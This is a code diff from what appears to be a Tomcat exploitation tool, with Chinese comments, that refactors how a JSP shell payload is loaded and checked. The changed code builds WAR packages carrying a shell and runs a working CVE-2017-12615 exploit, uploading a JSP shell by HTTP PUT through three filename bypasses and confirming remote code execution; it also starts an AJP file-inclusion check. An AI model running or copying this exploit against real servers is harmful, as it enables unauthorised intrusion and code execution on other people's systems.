@@ -130,7 +130,10 @@ def generate_war(config):
     返回:
         tuple: 包含WAR文件名、随机字符串和JSP文件名的元组
     """
-    shell_content = get_shell_content(config) or '<%-- 默认的 shell 内容 --%>'
+    shell_content = get_shell_content(config)
+    if not shell_content:
+        logger.error("[-] 未读取到 shell 载荷，无法生成 WAR 包")
+        return None, None, None
     random_string = generate_random_string()
     war_file_name = f"{random_string}.war"
     shell_file_name = f"{generate_random_string()}.jsp"
@@ -428,6 +431,11 @@ def validate_config(config):
                 logger.error(f"配置文件中 {section} 部分缺少 {field} 字段")
                 return False
 
+    # 校验内嵌 shell 载荷不能为空
+    if not get_shell_content(config):
+        logger.error("配置校验失败：files.shell_file_content 不能为空")
+        return False
+
     return True
 
 
@@ -446,43 +454,45 @@ def check_cve_2017_12615_and_cnvd_2020_10487(url, config):
     - exploit_url: 漏洞利用的URL。
     """
     try:
-        # 生成随机JSP文件名和shell内容
-        jsp_file_name = f"{generate_random_string()}.jsp"
-        shell_file_content = get_shell_content(config) or '<%-- 默认的 shell 内容 --%>'
-
-        headers = {
-            "User-Agent": getRandomUserAgent(),
-            "Connection": "close",
-            "Content-Type": "application/octet-stream"
-        }
-
         # 清理 URL 确保正确格式
         url = clean_url(url)
-        logger.info(f"{Fore.CYAN}[*] CVE-2017-12615 随机 JSP 文件地址: {url}/{jsp_file_name}{Style.RESET_ALL}")
+        # 读取并校验内嵌 shell 载荷，为空时跳过 CVE-2017-12615 上传检测
+        shell_file_content = get_shell_content(config)
+        if not shell_file_content:
+            logger.error("[-] 未读取到 shell 载荷，跳过 CVE-2017-12615 上传检测")
+        else:
+            # 生成随机JSP文件名
+            jsp_file_name = f"{generate_random_string()}.jsp"
+            headers = {
+                "User-Agent": getRandomUserAgent(),
+                "Connection": "close",
+                "Content-Type": "application/octet-stream"
+            }
+            logger.info(f"{Fore.CYAN}[*] CVE-2017-12615 随机 JSP 文件地址: {url}/{jsp_file_name}{Style.RESET_ALL}")
 
-        # 1. 检测CVE-2017-12615漏洞 (PUT方法上传JSP)
-        exploit_methods = [
-            f"{url}/{jsp_file_name}/",  # 利用方式 1: PUT /222.jsp/
-            f"{url}/{jsp_file_name}%20",  # 利用方式 2: PUT /222.jsp%20
-            f"{url}/{jsp_file_name}::$DATA"  # 利用方式 3: PUT /222.jsp::$DATA
-        ]
+            # 1. 检测CVE-2017-12615漏洞 (PUT方法上传JSP)
+            exploit_methods = [
+                f"{url}/{jsp_file_name}/",  # 利用方式 1: PUT /222.jsp/
+                f"{url}/{jsp_file_name}%20",  # 利用方式 2: PUT /222.jsp%20
+                f"{url}/{jsp_file_name}::$DATA"  # 利用方式 3: PUT /222.jsp::$DATA
+            ]
 
-        for idx, method_url in enumerate(exploit_methods):
-            response = requests.put(method_url, data=shell_file_content, headers=headers, verify=False, timeout=3)
-            if response.status_code in [201, 204]:
-                check_url = f"{url}/{jsp_file_name}"
-                check_response = requests.get(check_url, verify=False, timeout=3)
+            for idx, method_url in enumerate(exploit_methods):
+                response = requests.put(method_url, data=shell_file_content, headers=headers, verify=False, timeout=3)
+                if response.status_code in [201, 204]:
+                    check_url = f"{url}/{jsp_file_name}"
+                    check_response = requests.get(check_url, verify=False, timeout=3)
 
-                if check_response.status_code == 200:
-                    logger.info(
-                        f"{Fore.RED}[+] CVE-2017-12615 远程代码执行成功: {check_url} {Style.RESET_ALL} (利用方式: {method_url})")
-                    return True, "CVE-2017-12615", check_url  # 返回漏洞类型和URL
+                    if check_response.status_code == 200:
+                        logger.info(
+                            f"{Fore.RED}[+] CVE-2017-12615 远程代码执行成功: {check_url} {Style.RESET_ALL} (利用方式: {method_url})")
+                        return True, "CVE-2017-12615", check_url  # 返回漏洞类型和URL
+                    else:
+                        logger.warning(
+                            f"{Fore.RED}[!] CVE-2017-12615 文件上传成功，但访问失败: {check_url} {Style.RESET_ALL}")
                 else:
                     logger.warning(
-                        f"{Fore.RED}[!] CVE-2017-12615 文件上传成功，但访问失败: {check_url} {Style.RESET_ALL}")
-            else:
-                logger.warning(
-                    f"{Fore.GREEN}[-] 失败: CVE-2017-12615 漏洞利用方式{idx + 1} {Fore.WHITE}({response.status_code}) {Fore.BLUE}{method_url} {Style.RESET_ALL}")
+                        f"{Fore.GREEN}[-] 失败: CVE-2017-12615 漏洞利用方式{idx + 1} {Fore.WHITE}({response.status_code}) {Fore.BLUE}{method_url} {Style.RESET_ALL}")
 
         # 2. 检测漏洞 (AJP协议漏洞本地文件包含)
         tomcat_conn = None
